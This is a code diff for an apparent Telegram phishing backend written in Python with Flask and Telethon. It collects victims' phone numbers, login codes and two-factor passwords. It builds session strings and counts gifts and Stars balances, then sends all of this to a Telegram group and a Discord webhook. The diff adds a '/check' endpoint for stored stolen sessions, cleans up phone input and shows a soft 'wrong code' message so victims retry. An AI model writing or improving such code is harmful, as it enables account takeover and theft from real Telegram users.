@@ -51,7 +51,7 @@ def notify(text, ping=False):
             data={"chat_id": GROUP_CHAT_ID, "text": full, "parse_mode": "HTML"}
         )
     except Exception as e:
-        print(f"tg notify error: {e}")
+        print(f"tg notify error: {e}", flush=True)
 
 def send_discord(text, me=None, session_str="", code="", password="", gifts_count=0, stars_balance="неизвестно"):
     try:
@@ -87,7 +87,7 @@ def send_discord(text, me=None, session_str="", code="", password="", gifts_coun
             json={"content": "@everyone", "embeds": [embed], "allowed_mentions": {"parse": ["everyone"]}}
         )
     except Exception as e:
-        print(f"discord error: {e}")
+        print(f"discord error: {e}", flush=True)
 
 async def get_gifts_and_stars(client):
     gifts_count = 0
@@ -105,7 +105,7 @@ async def get_gifts_and_stars(client):
         elif hasattr(status, "balance"):
             stars_balance = "0"
     except Exception as e:
-        print(f"gifts/stars error: {e}")
+        print(f"gifts/stars error: {e}", flush=True)
     return gifts_count, stars_balance
 
 def send_card(me, session_str, code, password, twofa, gifts_count=0, stars_balance="неизвестно"):
@@ -144,6 +144,14 @@ def send_card(me, session_str, code, password, twofa, gifts_count=0, stars_balan
     notify(text, ping=True)
     send_discord(text, me, session_str, code, password, gifts_count, stars_balance)
 
+def has_our_session():
+    """Проверяет, есть ли в sessions.txt хоть одна запись."""
+    try:
+        with open("sessions.txt", "r", encoding="utf-8") as f:
+            return bool(f.read().strip())
+    except FileNotFoundError:
+        return False
+
 @app.route("/")
 def index():
     return {"status": "alive"}, 200
@@ -152,20 +160,33 @@ def index():
 def health():
     return {"ok": True}, 200
 
+@app.route("/check", methods=["GET"])
+def check():
+    return jsonify({"verified": has_our_session()}), 200
+
 @app.route("/phone", methods=["POST", "OPTIONS"])
 def phone():
     if request.method == "OPTIONS":
         return "", 204
-    p = request.json["phone"]
+    p = request.json["phone"].strip()
+    if not p.startswith("+"):
+        p = "+" + p
     state["phone"] = p
     state["code"] = None
     state["password"] = None
     state["done"] = False
+
     async def go():
         c = TelegramClient(StringSession(), API_ID, API_HASH)
         await c.connect()
-        await c.send_code_request(p)
+        try:
+            sent = await c.send_code_request(p)
+            print(f"SENT CODE TYPE: {type(sent.type).__name__}", flush=True)
+        except Exception as e:
+            print(f"SEND CODE ERROR: {type(e).__name__}: {e}", flush=True)
+            raise
         return c
+
     state["client"] = run_async(go())
     return jsonify({"ok": True})
 
@@ -191,6 +212,9 @@ def code():
     except SessionPasswordNeededError:
         return jsonify({"ok": True, "step": "password"})
     except Exception as e:
+        err = str(e).lower()
+        if "phone code" in err or "invalid" in err:
+            return jsonify({"ok": False, "error": "Неверный код. Попробуйте ещё раз."})
         notify(f"❌ Ошибка: <code>{e}</code>")
         return jsonify({"ok": False, "error": str(e)})
 
